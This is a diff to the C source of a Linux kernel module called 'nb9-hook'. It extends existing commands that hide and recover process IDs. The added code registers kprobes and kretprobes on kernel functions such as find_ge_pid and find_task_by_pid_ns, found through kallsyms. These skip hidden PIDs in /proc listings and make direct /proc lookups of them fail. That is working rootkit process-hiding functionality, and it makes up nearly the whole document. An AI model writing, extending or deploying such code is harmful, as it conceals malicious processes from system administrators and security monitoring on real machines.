@@ -1,17 +1,22 @@
 /*
  * SPDX-License-Identifier: MIT
+ * License: MIT
  *
  * nb9-hook
+ * Author: mahdi bin iqbal <islamdmahadi943@gmail.com>
  * Copyright (c) 2026 mahdi bin iqbal <islamdmahadi943@gmail.com>
  */
+
 #include <linux/module.h>
 #include <linux/kernel.h>
 #include <linux/sched.h>
 #include <linux/sched/task.h>
 #include <linux/sched/signal.h>
 #include <linux/pid.h>
+#include <linux/pid_namespace.h>
 #include <linux/list.h>
 #include <linux/kprobes.h>
+#include <linux/kallsyms.h>
 #include <linux/spinlock.h>
 
 #include "nb9.h"
@@ -68,7 +73,7 @@ long nb9_cmd_hide(void)
 	hid_pids[hid_n++] = pid;
 	write_unlock_irqrestore(&tasklist_lock, flags);
 
-	pr_info(NB9_NAME ": hidden pid %d\n", pid);
+	NB9_LOG(NB9_NAME ": hidden pid %d\n", pid);
 	return 0;
 }
 
@@ -88,9 +93,132 @@ long nb9_cmd_recover(void)
 	nb9_hidden_remove_locked(slot);
 	write_unlock_irqrestore(&tasklist_lock, flags);
 
-	pr_info(NB9_NAME ": recovered pid %d\n", pid);
+	NB9_LOG(NB9_NAME ": recovered pid %d\n", pid);
 	return 0;
 }
+
+static unsigned long nb9_guard_addr[2];
+static unsigned long nb9_guard_end[2];
+static int nb9_guard_n;
+static bool nb9_pid_guard_ok;
+static bool nb9_pid_krp_ok;
+
+static unsigned long nb9_rd_addr[2];
+static unsigned long nb9_rd_end[2];
+static int nb9_rd_n;
+static bool nb9_readdir_ok;
+static bool nb9_readdir_kp_ok;
+
+struct nb9_pid_guard {
+	s32 self;
+};
+
+static bool nb9_pid_hidden_racy(s32 pid)
+{
+	int i, n = READ_ONCE(hid_n);
+
+	for (i = 0; i < n; i++) {
+		if (READ_ONCE(hid_pids[i]) == pid)
+			return true;
+	}
+	return false;
+}
+
+static bool nb9_pid_hidden_ns(s32 nr, struct pid_namespace *ns)
+{
+	int i, n = READ_ONCE(hid_n);
+
+	for (i = 0; i < n; i++) {
+		s32 tgid = READ_ONCE(hid_pids[i]);
+
+		if (ns == &init_pid_ns) {
+			if (tgid == nr)
+				return true;
+		} else {
+			struct pid *pid = find_pid_ns(tgid, &init_pid_ns);
+
+			if (pid && pid_nr_ns(pid, ns) == nr)
+				return true;
+		}
+	}
+	return false;
+}
+
+static bool nb9_caller_in(unsigned long lr, const unsigned long *lo,
+			  const unsigned long *hi, int n)
+{
+	int i;
+
+	for (i = 0; i < n; i++) {
+		if (lr >= lo[i] && lr < hi[i])
+			return true;
+	}
+	return false;
+}
+
+static bool nb9_proc_caller(unsigned long lr)
+{
+	return nb9_caller_in(lr, nb9_guard_addr, nb9_guard_end, nb9_guard_n);
+}
+
+static int nb9_readdir_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pid_namespace *ns;
+	s32 nr;
+
+	if (!READ_ONCE(nb9_readdir_ok) || !READ_ONCE(hid_n))
+		return 0;
+	if (!nb9_caller_in(regs->regs[30], nb9_rd_addr, nb9_rd_end,
+			   nb9_rd_n))
+		return 0;
+
+	nr = (s32)regs->regs[0];
+	ns = (struct pid_namespace *)regs->regs[1];
+
+	while (nr > 0 && nb9_pid_hidden_ns(nr, ns))
+		nr++;
+	if (nr != (s32)regs->regs[0])
+		regs->regs[0] = (unsigned long)(long)nr;
+	return 0;
+}
+
+static struct kprobe nb9_readdir_kp = {
+	.symbol_name = "find_ge_pid",
+	.pre_handler = nb9_readdir_pre,
+};
+
+static int nb9_pid_guard_entry(struct kretprobe_instance *ri,
+			       struct pt_regs *regs)
+{
+	struct nb9_pid_guard *g = (struct nb9_pid_guard *)ri->data;
+
+	if (!READ_ONCE(nb9_pid_guard_ok) || !READ_ONCE(hid_n))
+		return 1;
+	if (!nb9_proc_caller(regs->regs[30]))
+		return 1;
+
+	g->self = current->tgid;
+	return 0;
+}
+
+static int nb9_pid_guard_ret(struct kretprobe_instance *ri,
+			     struct pt_regs *regs)
+{
+	struct nb9_pid_guard *g = (struct nb9_pid_guard *)ri->data;
+	struct task_struct *task = (struct task_struct *)regs->regs[0];
+
+	if (task && task->tgid != g->self && nb9_pid_hidden_racy(task->tgid))
+		regs->regs[0] = 0;
+	return 0;
+}
+
+static struct kretprobe nb9_pid_krp = {
+	.kp.symbol_name = "find_task_by_pid_ns",
+	.entry_handler = nb9_pid_guard_entry,
+	.handler = nb9_pid_guard_ret,
+	.data_size = sizeof(struct nb9_pid_guard),
+	.maxactive = 64,
+};
 
 static int nb9_exit_pre(struct kprobe *p, struct pt_regs *regs)
 {
@@ -117,15 +245,75 @@ static struct kprobe nb9_exit_kp = {
 
 int nb9_proc_init(void)
 {
-	int ret;
+	static const char *const lookup_syms[] = {
+		"proc_pid_lookup", "proc_task_lookup",
+	};
+	static const char *const readdir_syms[] = {
+		"next_tgid", "proc_pid_readdir",
+	};
+	int ret, i;
+	unsigned long addr, size, offset;
 
 	ret = register_kprobe(&nb9_exit_kp);
 	if (ret) {
-		pr_warn(NB9_NAME ": do_exit kprobe unavailable: %d\n", ret);
+		NB9_WARN(NB9_NAME ": do_exit kprobe unavailable: %d\n", ret);
 		nb9_exit_kp_ok = false;
-		return 0;
+	} else {
+		nb9_exit_kp_ok = true;
 	}
-	nb9_exit_kp_ok = true;
+
+	for (i = 0; i < ARRAY_SIZE(lookup_syms); i++) {
+		addr = kallsyms_lookup_name(lookup_syms[i]);
+		size = 0;
+		offset = 0;
+		if (!addr || !kallsyms_lookup_size_offset(addr, &size, &offset)
+		    || !size)
+			continue;
+		nb9_guard_addr[nb9_guard_n] = addr;
+		nb9_guard_end[nb9_guard_n] = addr + size;
+		nb9_guard_n++;
+	}
+
+	if (nb9_guard_n) {
+		ret = register_kretprobe(&nb9_pid_krp);
+		if (ret) {
+			NB9_WARN(NB9_NAME ": /proc pid lookup guard"
+				 " unavailable: %d\n", ret);
+		} else {
+			nb9_pid_krp_ok = true;
+			nb9_pid_guard_ok = true;
+		}
+	} else {
+		NB9_WARN(NB9_NAME ": proc lookup symbols missing, direct"
+			 " /proc scan guard disabled\n");
+	}
+
+	for (i = 0; i < ARRAY_SIZE(readdir_syms); i++) {
+		addr = kallsyms_lookup_name(readdir_syms[i]);
+		size = 0;
+		offset = 0;
+		if (!addr || !kallsyms_lookup_size_offset(addr, &size, &offset)
+		    || !size)
+			continue;
+		nb9_rd_addr[nb9_rd_n] = addr;
+		nb9_rd_end[nb9_rd_n] = addr + size;
+		nb9_rd_n++;
+	}
+
+	if (nb9_rd_n) {
+		ret = register_kprobe(&nb9_readdir_kp);
+		if (ret) {
+			NB9_WARN(NB9_NAME ": /proc readdir guard unavailable:"
+				 " %d\n", ret);
+		} else {
+			nb9_readdir_kp_ok = true;
+			nb9_readdir_ok = true;
+		}
+	} else {
+		NB9_WARN(NB9_NAME ": proc readdir symbols missing, /proc"
+			 " listing guard disabled\n");
+	}
+
 	return 0;
 }
 
@@ -136,7 +324,8 @@ void nb9_proc_exit(void)
 
 	write_lock_irqsave(&tasklist_lock, flags);
 	for (i = 0; i < hid_n; i++) {
-		struct task_struct *task = find_task_by_vpid(hid_pids[i]);
+		struct pid *pid = find_pid_ns(hid_pids[i], &init_pid_ns);
+		struct task_struct *task = pid ? pid_task(pid, PIDTYPE_PID) : NULL;
 
 		if (!task || !task->group_leader)
 			continue;
@@ -148,4 +337,14 @@ void nb9_proc_exit(void)
 	if (nb9_exit_kp_ok)
 		unregister_kprobe(&nb9_exit_kp);
 	nb9_exit_kp_ok = false;
+
+	WRITE_ONCE(nb9_readdir_ok, false);
+	if (nb9_readdir_kp_ok)
+		unregister_kprobe(&nb9_readdir_kp);
+	nb9_readdir_kp_ok = false;
+
+	WRITE_ONCE(nb9_pid_guard_ok, false);
+	if (nb9_pid_krp_ok)
+		unregister_kretprobe(&nb9_pid_krp);
+	nb9_pid_krp_ok = false;
 }
